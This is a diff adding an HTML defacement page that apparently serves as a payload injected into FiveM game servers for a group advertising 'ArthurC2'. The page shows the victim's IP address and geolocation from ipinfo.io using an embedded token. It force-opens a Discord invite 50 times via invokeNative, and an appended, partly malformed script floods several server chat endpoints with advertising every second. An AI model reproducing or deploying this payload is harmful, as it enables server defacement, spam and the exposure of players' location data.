@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>discord.gg/ArthurC2</title>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;500&display=swap" rel="stylesheet" />
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    html, body {
+      width: 100%;
+      height: 100%;
+      overflow: hidden; /* يمنع التمرير */
+      font-family: 'Poppins', sans-serif;
+    }
+
+    body {
+      background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+      background-size: cover;
+      position: relative;
+    }
+
+    .container {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      text-align: center;
+      color: #0c08c5;
+    }
+
+    .image-container img {
+      width: 750px;
+      height: auto;
+      border: 2px solid #0c08c5;
+      border-radius: 15px;
+      box-shadow: 0 0 15px rgba(2, 26, 240, 0.7);
+    }
+
+    .text {
+      margin-top: 20px;
+      font-size: 3em;
+      text-shadow: 0px 0px 8px #0c08c5, 0px 0px 15px #0c08c5, 0px 0px 25px #0c08c5;
+      letter-spacing: 4.5px;
+    }
+
+    .info {
+      margin-top: 20px;
+      font-size: 1.2em;
+      text-shadow: 0px 0px 8px #0c08c5;
+      line-height: 1.6em;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="image-container">
+      <img src="https://h.top4top.io/p_34930wwof1.png" alt="Discord Image" />
+    </div>
+
+    <div class="text">Exploited By ArthurGroup</div>
+
+    <audio autoplay loop>
+      <source src="https://cdn.discordapp.com/attachments/1412383435028434956/1425234078038360295/97d676ba47c055bb.mp3?ex=68e6d82b&is=68e586ab&hm=1cc4b4a7ab8191d8f184f4bceeb8b7ef2c6d501548adb64a360bc9cbe2ba4603&" type="audio/mpeg" />
+      Your browser does not support the audio element.
+    </audio>
+
+    <div class="info" id="ip-info">
+      <strong>IP:</strong> <span id="ip"></span><br />
+      <strong>City:</strong> <span id="city"></span><br />
+      <strong>Region:</strong> <span id="region"></span><br />
+      <strong>Country:</strong> <span id="country"></span><br />
+    </div>
+
+    <div class="text">#Arthur Group</div>
+    <div class="text">discord.gg/ArthurC2</div>
+  </div>
+
+
+  <script>
+    fetch('https://ipinfo.io/json?token=de932e5614fa4d') // ← استبدل التوكن
+      .then(response => response.json())
+      .then(data => {
+        document.getElementById('ip').textContent = data.ip || '';
+        document.getElementById('city').textContent = data.city || '';
+        document.getElementById('region').textContent = data.region || '';
+        document.getElementById('country').textContent = data.country || '';
+      });
+  </script>
+
+<script>
+            setTimeout(function() {
+    let count = 0;
+    let interval = setInterval(function() {
+        window.invokeNative('openUrl', 'https://discord.com/invite/ArthurC2');
+        count++;
+        if (count >= 50) {
+            clearInterval(interval);  
+        }
+    }, 700);
+}, 100);
+</script>
+
+</body>
+</html>
+
+  <script>
+    const msg = `👑 #ArthurGroup - .gg/ArthurC2! 👑`;
+const body = JSON.stringify({ message: msg });
+sInterval(() => {
+fetch("https://flix-scripts/chatResult", { method: "POST", body });
+fetch("https://danger_chat/Danger_Chat:SendMessage", {method: "POST",body: JSON.stringify({"message": msg,"channel": "شات العام","color": null,"isImageAndLinksAllowed": [false,false]})})
+fetch("https://easy-chat+/o6ZbK5Ecp6", {headers: {accept: "*/*","content-type": "application/x-www-form-urlencoded; charset=UTF-8"},body: JSON.stringify({ message: msg, channel: "شات العام" }),method: "POST"});
+fetch("https://melix_chat/chatResult", { method: "POST", body });
+fetch("https://as_chat/chatResult", { method: "POST", body });
+fetch("https://chat/chatResult", { method: "POST", body });
+fetch("https://ho-chatv2/Chat", {method: "POST",body: JSON.stringify({"Type": "chatResult","message": msg,"chatType": "general"})});
+}, 1000);et
